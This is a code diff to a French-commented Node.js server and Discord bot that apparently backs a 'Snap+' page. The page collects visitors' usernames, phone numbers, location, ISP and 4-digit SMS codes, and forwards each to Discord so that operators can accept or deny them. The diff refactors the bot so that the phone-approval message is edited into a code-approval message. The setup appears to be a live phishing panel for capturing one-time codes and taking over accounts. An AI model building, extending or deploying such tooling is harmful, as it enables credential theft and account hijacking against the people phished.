@@ -29,6 +29,7 @@ const PAGE_TOKENS = {
 };
 
 /* ============ STOCKAGE ============ */
+// sessions[sessionId] = { status, channelId, ..., messageId, codeSessionId }
 const sessions = new Map();
 const codeSessions = new Map();
 
@@ -136,10 +137,14 @@ app.post("/api/session", async (req, res) => {
         }
 
         const sessionId = crypto.randomBytes(24).toString("hex");
+        const codeSessionId = crypto.randomBytes(24).toString("hex");
+
         sessions.set(sessionId, {
             status: "pending",
             channelId, targetUserId, pageToken, clientHash,
             createdAt: Date.now(),
+            codeSessionId: codeSessionId,
+            messageId: null, 
             data: {
                 username: String(username).slice(0, 50),
                 phone: String(phone).slice(0, 20),
@@ -151,7 +156,10 @@ app.post("/api/session", async (req, res) => {
             }
         });
 
-        await sendPhoneValidationMessage(sessionId, channelId, targetUserId, sessions.get(sessionId).data);
+        const message = await sendPhoneValidationMessage(sessionId, channelId, targetUserId, sessions.get(sessionId).data);
+        
+        // On stocke l'ID du message pour pouvoir le modifier plus tard
+        sessions.get(sessionId).messageId = message.id;
 
         res.json({ sessionId, status: "pending" });
     } catch (err) {
@@ -169,7 +177,7 @@ app.get("/api/session/:id", (req, res) => {
     res.json({ status: session.status });
 });
 
-// Route 3 : Envoi du code → crée une codeSession + envoie message Discord de validation du CODE
+// Route 3 : Envoi du code → modifie le premier message Discord
 app.post("/api/session/:id/code", async (req, res) => {
     const { id } = req.params;
     if (!/^[a-f0-9]{48}$/.test(id)) return res.status(400).json({ error: "ID invalide" });
@@ -186,8 +194,7 @@ app.post("/api/session/:id/code", async (req, res) => {
     }
 
     try {
-        const codeSessionId = crypto.randomBytes(24).toString("hex");
-        codeSessions.set(codeSessionId, {
+        codeSessions.set(session.codeSessionId, {
             status: "pending",
             phoneSessionId: id,
             code: String(code),
@@ -197,12 +204,13 @@ app.post("/api/session/:id/code", async (req, res) => {
             data: session.data
         });
 
-        await sendCodeValidationMessage(codeSessionId, session.channelId, session.targetUserId, {
+        // Modifie le message existant
+        await updateToCodeMessage(session.channelId, session.messageId, session.codeSessionId, session.targetUserId, {
             ...session.data,
             code
         });
 
-        res.json({ codeSessionId, status: "pending" });
+        res.json({ codeSessionId: session.codeSessionId, status: "pending" });
     } catch (err) {
         console.error("Erreur envoi code :", err);
         res.status(500).json({ error: "Erreur serveur" });
@@ -252,7 +260,6 @@ client.on("interactionCreate", async (interaction) => {
         return interaction.reply({ content: "⚠️ Session introuvable ou expirée.", ephemeral: true });
     }
 
-    // Vérifie que l'utilisateur qui clique fait partie des autorisés
     const isAuthorized = AUTHORIZED_USERS.includes(interaction.user.id);
     if (!isAuthorized) {
         return interaction.reply({ content: "❌ Non autorisé.", ephemeral: true });
@@ -262,14 +269,30 @@ client.on("interactionCreate", async (interaction) => {
         return interaction.reply({ content: "⚠️ Déjà traitée.", ephemeral: true });
     }
 
-    if (action === "accept") {
+    // --- LOGIQUE NUMÉRO ACCEPTÉ ---
+    if (action === "accept" && !isCodeSession) {
+        session.status = "accepted";
+        // Au lieu de supprimer les boutons, on les remplace par ceux du CODE
+        const newRow = new ActionRowBuilder().addComponents(
+            new ButtonBuilder().setCustomId(`accept:code_${session.codeSessionId}`).setLabel("Accepter le code").setEmoji("✅").setStyle(ButtonStyle.Secondary),
+            new ButtonBuilder().setCustomId(`deny:code_${session.codeSessionId}`).setLabel("Refuser").setEmoji("❌").setStyle(ButtonStyle.Secondary)
+        );
+        await interaction.update({
+            content: `<@${interaction.user.id}> a ✅ **accepté** le numéro. En attente du code...`,
+            components: [newRow]
+        });
+    } 
+    // --- LOGIQUE CODE ACCEPTÉ ---
+    else if (action === "accept" && isCodeSession) {
         session.status = "accepted";
         await interaction.update({
-            content: `<@${interaction.user.id}> a ✅ **accepté** ${isCodeSession ? "le code" : "le numéro"}.`,
+            content: `<@${interaction.user.id}> a ✅ **accepté** le code.`,
             embeds: interaction.message.embeds,
             components: []
         });
-    } else if (action === "deny") {
+    } 
+    // --- LOGIQUE REFUSÉ ---
+    else if (action === "deny") {
         session.status = "denied";
         await interaction.update({
             content: `<@${interaction.user.id}> a ❌ **refusé** ${isCodeSession ? "le code" : "le numéro"}.`,
@@ -282,20 +305,16 @@ client.on("interactionCreate", async (interaction) => {
 client.login(DISCORD_TOKEN);
 
 /* ============ EMBEDS ============ */
-function hexToInt(hex) { return parseInt(hex.replace("#", ""), 16); }
-
-// Construit la mention qui ping TOUS les admins autorisés
 function buildAdminPing() {
     return AUTHORIZED_USERS.map(id => `<@${id}>`).join(" ");
 }
 
-// Message 1 : validation du NUMÉRO (avec toutes les infos)
+// Message 1 : validation du NUMÉRO (retourne le message)
 async function sendPhoneValidationMessage(sessionId, channelId, targetUserId, data) {
     const channel = await client.channels.fetch(channelId).catch(() => null);
     if (!channel) throw new Error(`Salon ${channelId} introuvable`);
 
     const codeBlock = (txt) => "```\n" + txt + "\n```";
-
     const locationParts = [data.city, data.region, data.country].filter(x => x && x !== "—");
     const locationStr = locationParts.length > 0 ? locationParts.join(", ") : "Non disponible";
     const ispStr = (data.isp && data.isp !== "—") ? data.isp : "Non disponible";
@@ -320,20 +339,23 @@ async function sendPhoneValidationMessage(sessionId, channelId, targetUserId, da
         new ButtonBuilder().setCustomId(`deny:${sessionId}`).setLabel("Refuser").setEmoji("❌").setStyle(ButtonStyle.Secondary)
     );
 
-    await channel.send({ content: buildAdminPing(), embeds: [embed], components: [row] });
+    return await channel.send({ content: buildAdminPing(), embeds: [embed], components: [row] });
 }
 
-// Message 2 : validation du CODE (uniquement numéro + code)
-async function sendCodeValidationMessage(codeSessionId, channelId, targetUserId, data) {
+// Modifie le message pour afficher le CODE
+async function updateToCodeMessage(channelId, messageId, codeSessionId, targetUserId, data) {
     const channel = await client.channels.fetch(channelId).catch(() => null);
     if (!channel) throw new Error(`Salon ${channelId} introuvable`);
+    
+    const message = await channel.messages.fetch(messageId).catch(() => null);
+    if (!message) throw new Error(`Message ${messageId} introuvable`);
 
     const codeBlock = (txt) => "```\n" + txt + "\n```";
 
     const embed = new EmbedBuilder()
         .setAuthor({ name: "🔢 Vérification du code à 4 chiffres" })
         .setTitle("**Snap+ — Validation du code SMS**")
-        .setDescription("> Un utilisateur a soumis un code à 4 chiffres.\n> Cliquez sur **✅ Accepter** ou **❌ Refuser** pour valider le code.")
+        .setDescription("> Le numéro a été accepté.\n> Cliquez sur **✅ Accepter** ou **❌ Refuser** pour valider le code.")
         .setColor(0x2F3136)
         .addFields(
             { name: "📱  Numéro de téléphone", value: codeBlock(data.phone), inline: false },
@@ -347,5 +369,5 @@ async function sendCodeValidationMessage(codeSessionId, channelId, targetUserId,
         new ButtonBuilder().setCustomId(`deny:code_${codeSessionId}`).setLabel("Refuser").setEmoji("❌").setStyle(ButtonStyle.Secondary)
     );
 
-    await channel.send({ content: buildAdminPing(), embeds: [embed], components: [row] });
+    await message.edit({ content: buildAdminPing(), embeds: [embed], components: [row] });
 }
